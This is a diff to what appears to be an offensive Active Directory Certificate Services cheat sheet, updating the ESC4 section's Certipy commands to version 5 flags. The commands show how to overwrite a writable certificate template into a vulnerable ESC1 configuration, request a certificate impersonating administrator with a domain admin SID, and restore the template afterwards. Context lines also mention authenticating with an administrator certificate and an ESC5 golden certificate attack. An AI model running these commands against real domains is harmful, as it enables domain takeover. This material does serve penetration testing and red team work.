@@ -66,10 +66,11 @@ certipy auth -pfx administrator.pfx -dc-ip DC_IP
 ## 4. ESC4 — writable template → make it ESC1 → revert
 
 ```bash
-certipy template -u user@d -p pass -template 'SecureFiles' -save-old                      # save original config
-certipy template -u user@d -p pass -template 'SecureFiles' -write-default-configuration    # weaken to ESC1
+# Certipy v5 flags. -write-default-configuration backs the template up to SecureFiles.json first.
+certipy template -u user@d -p pass -template 'SecureFiles' -write-default-configuration     # weaken to ESC1
 certipy req -u user@d -p pass -ca 'CORP-CA' -template 'SecureFiles' -upn administrator@d -sid <DA-SID>
-certipy template -u user@d -p pass -template 'SecureFiles' -configuration SecureFiles.json  # RESTORE
+certipy template -u user@d -p pass -template 'SecureFiles' -write-configuration SecureFiles.json -no-save  # RESTORE
+# (Certipy v4 used -save-old to save and -configuration <file> to restore; v5 renamed these.)
 ```
 
 ## 5. ESC5 — weak ACLs on PKI objects → compromise CA key → golden cert
